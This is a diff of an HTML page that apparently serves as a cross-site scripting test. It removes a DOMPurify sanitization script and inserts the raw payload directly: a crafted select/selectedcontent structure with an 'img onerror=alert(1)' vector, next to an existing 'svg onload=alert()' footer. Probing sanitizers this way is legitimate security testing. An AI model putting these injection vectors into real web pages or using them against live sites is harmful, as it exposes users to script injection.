@@ -28,18 +28,7 @@ info:
     </form>
   </div>
 </div>
-<script>
-const dirty =
-  '<select><button><selectedcontent></selectedcontent></button>' +
-  '<option selected=javascript:1>' +
-  '<img src=x onerror=alert(1)>x' +
-  '</option></select>';
-
-const clean = DOMPurify.sanitize(dirty);
-console.log(clean);
-
-document.body.innerHTML = clean;
-</script>
+<select><button><selectedcontent></selectedcontent></button><option selected=javascript:1><img src=x onerror=alert(1)>x</option></select>
 <!-- Footer with your name -->
 <div style="position: fixed; bottom: 10px; right: 10px; font-size: 12px; color: #888;">
   <svg onload=alert()>
